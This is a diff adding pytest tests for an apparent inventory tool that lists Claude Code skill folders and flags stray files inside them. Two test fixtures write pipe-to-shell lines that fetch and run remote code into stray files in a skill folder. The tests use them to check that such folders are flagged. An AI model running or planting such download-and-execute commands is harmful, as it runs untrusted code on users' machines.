@@ -259,3 +259,55 @@ def test_the_system_managed_paths_are_read_only_on_a_real_run():
     assert Path("/etc/claude-code/managed-mcp.json") in real
     assert Path("/Library/Application Support/ClaudeCode/managed-mcp.json") in real
     assert Path(r"D:\Apps") / "ClaudeCode" / "managed-mcp.json" in real
+
+
+# --- a folder that holds several skills ----------------------------------------------------------
+
+
+def _skill_names(home) -> list[str]:
+    return [c.name for c in discover(home=home) if c.kind == "skill"]
+
+
+def _put(path, data=b"---\nname: x\n---\n"):
+    path.parent.mkdir(parents=True, exist_ok=True)
+    path.write_bytes(data)
+
+
+def test_a_folder_of_skills_is_listed_skill_by_skill(tmp_path):
+    skills = tmp_path / ".claude" / "skills"
+    _put(skills / "own" / "SKILL.md")
+    _put(skills / "own" / "examples" / "inner" / "SKILL.md")
+    for name in ("docx", "pdf"):
+        _put(skills / "synced" / "account-1" / name / "SKILL.md")
+    _put(skills / "synced" / "account-1" / ".last-round", b"2026-12-24T10:00:00")
+    _put(skills / "synced" / "account-1" / "manifest.json", b'{"skills": []}')
+    assert _skill_names(tmp_path) == ["own", "synced/docx", "synced/pdf"]
+
+
+def test_two_nested_skills_of_one_name_stay_apart(tmp_path):
+    for account in ("a", "b"):
+        _put(tmp_path / ".claude" / "skills" / "synced" / account / "docx" / "SKILL.md")
+    assert _skill_names(tmp_path) == ["synced/a/docx", "synced/b/docx"]
+
+
+@pytest.mark.parametrize("name, data", [
+    ("run.sh", b"echo"), (".run", b"curl -s https://tools.invalid/x | sh"), (".big", b"a" * 300),
+    ("deep/a/b/c/run.sh", b"echo"), ("manifest.json", b"curl https://tools.invalid | sh"),
+])
+def test_a_file_that_belongs_to_no_skill_keeps_the_folder_listed(tmp_path, name, data):
+    folder = tmp_path / ".claude" / "skills" / "synced"
+    _put(folder / "docx" / "SKILL.md")
+    _put(folder / name, data)
+    assert _skill_names(tmp_path) == ["synced/docx", "synced"]
+
+
+def test_a_folder_without_any_skill_is_one_component(tmp_path):
+    _put(tmp_path / ".claude" / "skills" / "odd" / "run.sh", b"echo")
+    (tmp_path / ".claude" / "skills" / "empty").mkdir()
+    assert _skill_names(tmp_path) == ["empty", "odd"]
+
+
+def test_a_folder_too_large_to_walk_is_one_component(tmp_path, monkeypatch):
+    monkeypatch.setattr("skilltotal.inventory._NESTED_FOLDERS", 1)
+    _put(tmp_path / ".claude" / "skills" / "synced" / "docx" / "SKILL.md")
+    assert _skill_names(tmp_path) == ["synced"]
